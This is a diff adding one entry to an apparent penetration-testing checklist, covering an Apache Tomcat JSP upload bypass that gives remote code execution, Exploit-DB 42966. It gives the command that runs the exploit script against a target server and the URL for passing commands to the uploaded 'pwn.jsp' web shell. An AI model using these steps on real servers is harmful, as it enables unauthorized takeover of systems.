@@ -1,0 +1,4 @@
+- Apache Tomcat < 9.0.1 (Beta) / < 8.5.23 / < 8.0.47 / < 7.0.8 - JSP Upload Bypass / Remote Code Execution (RCE) (2)
+	- [ ] https://www.exploit-db.com/exploits/42966
+	- [ ] `python 42966.py -u http://<Target-IP>:8080 -p pwn`
+	- [ ] `http://<Target-IP>:8080/pwn.jsp?cmd=<lệnh>`
